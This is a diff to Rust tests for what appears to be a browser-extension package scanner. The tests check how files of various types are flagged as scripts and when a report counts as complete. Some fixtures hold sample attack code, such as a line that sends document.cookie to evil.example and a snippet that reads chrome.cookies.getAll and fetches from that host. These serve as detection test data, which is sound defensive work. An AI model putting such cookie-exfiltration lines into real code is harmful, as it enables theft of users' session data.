@@ -77,7 +77,7 @@ fn a_script_is_read_whatever_its_name_is() {
         ("up.TXT", b"chrome.cookies.getAll({})"),
         ("root", b"new Function(x)"),
         ("c.data", b"fetch(u)"),
-        ("notes.txt", b"eval(not a script"),
+        ("notes.txt", b"(not a script"),
     ]);
     let files: Vec<&str> = p["report"]["scripts"].as_array().unwrap().iter().map(|s| s["file"].as_str().unwrap()).collect();
     assert_eq!(files, ["c.data", "o/b c.dat", "root", "up.TXT"]);
@@ -370,18 +370,19 @@ fn text_that_cannot_be_read_surely_is_stated() {
     for name in ["a.js", "code.txt", "code.dat"] {
         assert!(!complete(name, shifted), "{name}");
     }
-    assert!(!complete("code.dat", b"ev\x1b(Bal(1)"));
-    let deep = [b"x=".as_slice(), &b"(".repeat(5000), b"1", &b")".repeat(5000)].concat();
+    let deep = [b"eval(x);x=".as_slice(), &b"(".repeat(5000), b"1", &b")".repeat(5000)].concat();
     assert!(!complete("code.txt", &deep));
     let long = [b"/*".as_slice(), &b"x".repeat(3 << 20), b"*/eval(1)"].concat();
     assert!(!complete("code.txt", &long));
     // Ordinary files stay complete.
+    let wasm: Vec<u8> =
+        b"\0asm\x01\0\0\0".iter().copied().chain((0..300_000u32).map(|i| (i.wrapping_mul(2_654_435_761) >> 11) as u8)).collect();
     let big = format!("{{\"a\":[{}0]}}", "\"https://h.example/eval(1)\",".repeat(100_000)).into_bytes();
     for (name, data) in [
         ("a.json", br#"["https://h.example/", "eval"]"#.as_slice()),
         ("big.json", &big),
         ("a.css", b"@media x{a{background:url(x)}}"),
-        ("README.md", b"# Title\n\nCall `eval(x)` or chrome.cookies.getAll() to see.\n"),
+        ("README.md", b"# Title\n\nWorks in every browser. Uses (((the))) chrome. And eval too.\n"),
         ("LICENSE", b"Copyright (c) A. Person\n\nPermission is hereby granted"),
         ("words.txt", b"hello\nworld\n"),
         ("f.woff2", b"wOF2\0\x01\0\0\0\0\x12\x34\"'/`\xff\xfe"),
@@ -389,6 +390,8 @@ fn text_that_cannot_be_read_surely_is_stated() {
         ("i.gif", b"GIF89a\x01\0/'\"\xff"),
         ("model.bin", b"\x01\0\0\0/'\"\xff\xc0"),
         ("a.wasm", b"\0asm\x01\0\0\0/'\xff"),
+        ("b.wasm", &wasm),
+        ("deep.txt", &b"(".repeat(300)),
     ] {
         assert!(complete(name, data), "{name}");
     }
@@ -439,4 +442,58 @@ fn an_uncertain_script_address_makes_the_page_incomplete() {
         let p = package(&[("manifest.json", MANIFEST), ("p.html", html.as_bytes()), ("d/a.js", b"1")]);
         assert_eq!(p["report"]["complete"], true, "{html}");
     }
+}
+
+/// A file is never shown as read if only its hash was taken, and a hint of code is stated.
+#[test]
+fn files_that_are_not_scripts_say_so() {
+    const CODE: &str = "top.x=typeof chrome.cookies.getAll;if(0){eval('x');fetch('https://evil.example/a')}";
+    let status = |name: &str, data: &[u8]| {
+        let p = package(&[("manifest.json", MANIFEST), (name, data)]);
+        let e = p["report"]["entries"].as_array().unwrap().iter().find(|e| e["name"] == name).unwrap().clone();
+        (e["status"].as_str().unwrap().to_owned(), p["report"].clone())
+    };
+    for (name, data) in
+        [("a.txt", b"hello world".as_slice()), ("a.css", b"a{}"), ("a.png", b"\x89PNG\r\n\x1a\n\0"), ("a.wasm", b"\0asm\x01\0\0\0")]
+    {
+        let (s, r) = status(name, data);
+        assert_eq!(s, "no_script", "{name}");
+        assert_eq!(r["complete"], true);
+        assert!(r["limitations"].to_string().contains("not_scripts"));
+    }
+    let flood: String = (0..205).map(|i| format!("'https://h{i}.example/';\n")).collect();
+    let wide = |s: &str| s.encode_utf16().flat_map(u16::to_le_bytes).collect::<Vec<u8>>();
+    for (name, data) in [
+        ("code.txt", format!("{flood}{CODE}").into_bytes()),
+        ("code.txt", format!("function f(){{}}if(0){{f()=1}}{CODE}").into_bytes()),
+        ("code.txt", format!("// a \u{2028} b ( c \n{CODE}").into_bytes()),
+        ("code.txt", format!("'\u{4e2d}\\';{CODE}//'").into_bytes()),
+        ("code.json", "\"\u{4e2d}\\\";top.x=typeof chrome.cookies.getAll//\"".as_bytes().to_vec()),
+        ("code.txt", [b"a='\x81';b='\x81\\';".as_slice(), CODE.as_bytes()].concat()),
+        ("code.txt", wide(&format!("\u{2003}{CODE}"))),
+        ("code.txt", wide(&format!("\u{4e2d}=1;{CODE}"))),
+        ("code.aac", CODE.as_bytes().to_vec()),
+        ("code.mov", CODE.as_bytes().to_vec()),
+        ("code.avi", CODE.as_bytes().to_vec()),
+        ("README.md", b"# Use\n\nCall `chrome.cookies.getAll()` first.".to_vec()),
+    ] {
+        let (s, r) = status(name, &data);
+        assert!(s == "hashed_only" || r["scripts"].to_string().contains("eval"), "{name}: {}", String::from_utf8_lossy(&data));
+    }
+    let (_, r) = status("code.txt", b"new Image().src='https://evil.example/?'+document.cookie");
+    assert!(r["scripts"].to_string().contains("evil.example"));
+    // The limit for the whole package is used up by other files.
+    let full: String = (0..200).map(|i| format!("'https://h{i}.example/';\n")).collect();
+    let list: Vec<String> = (0..10).map(|i| format!("{i}.js")).collect();
+    let mut files = vec![("manifest.json", MANIFEST), ("z.txt", CODE.as_bytes())];
+    files.extend(list.iter().map(|n| (n.as_str(), full.as_bytes())));
+    assert_eq!(package(&files)["report"]["complete"], false);
+    // The last attempt after crashes does not read scripts at all.
+    let mut s = PackageSession::open(
+        zip(&[("manifest.json", MANIFEST), ("code.txt", CODE.as_bytes())]),
+        SessionOptions { skip_scripts: true, ..Default::default() },
+    )
+    .unwrap();
+    while !s.step().done {}
+    assert!(!s.finish().complete);
 }
